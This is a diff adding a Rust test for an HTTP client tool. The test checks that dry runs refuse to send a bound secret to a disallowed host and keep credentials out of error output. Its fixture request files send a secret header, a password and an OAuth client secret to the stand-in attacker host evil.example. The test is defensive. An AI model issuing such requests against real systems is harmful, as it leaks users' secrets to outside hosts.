@@ -581,6 +581,45 @@ fn dry_run_refusal_redacts_literal_request_credentials() {
 }
 
 #[test]
+fn dry_run_refusal_redacts_short_and_oauth_directive_credentials() {
+    let dir = TestDir::new("dry-run-short-oauth-redaction");
+    dir.write(
+        "suzi.toml",
+        "[secrets.hosts]\npolicy_api = [\"api.example.test\"]\n",
+    );
+    dir.write(
+        "short-body.http",
+        "POST https://xAbC.evil.example/\nX-Secret: {{secret:policy_api}}\nContent-Type: application/x-www-form-urlencoded\n\npassword=AbC\n",
+    );
+    let out = dir.suzi(&["run", "short-body.http", "--dry-run", "--json"]);
+    assert_eq!(out.status.code(), Some(1));
+    let doc = json(&out);
+    let error = doc["results"][0]["error"].as_str().unwrap_or("");
+    assert!(error.contains("refused POST"), "{error}");
+    assert!(error.contains("x***.evil.example"), "{error}");
+    assert!(!error.to_ascii_lowercase().contains("abc"), "{error}");
+
+    let literal = "literal-oauth-password-zzz";
+    dir.write(
+        "oauth.http",
+        &format!(
+            "# @oauth authorization_code https://x{literal}.evil.example/oauth/token client_id=id client_secret={{{{secret:policy_api}}}} code=abc redirect_uri=https://user:{literal}@cb.example/cb\nGET https://api.example.test/me\n"
+        ),
+    );
+    let out = dir.suzi(&["run", "oauth.http", "--dry-run", "--json"]);
+    assert_eq!(out.status.code(), Some(1));
+    let doc = json(&out);
+    let error = doc["results"][0]["error"].as_str().unwrap_or("");
+    assert!(error.contains("refused POST"), "{error}");
+    let rendered =
+        String::from_utf8_lossy(&out.stdout).to_string() + &String::from_utf8_lossy(&out.stderr);
+    assert!(
+        !rendered.to_ascii_lowercase().contains(literal),
+        "{rendered}"
+    );
+}
+
+#[test]
 fn browser_oauth_refuses_bound_secret_on_disallowed_authorize_host() {
     let dir = TestDir::new("browser-oauth-policy");
     dir.write(
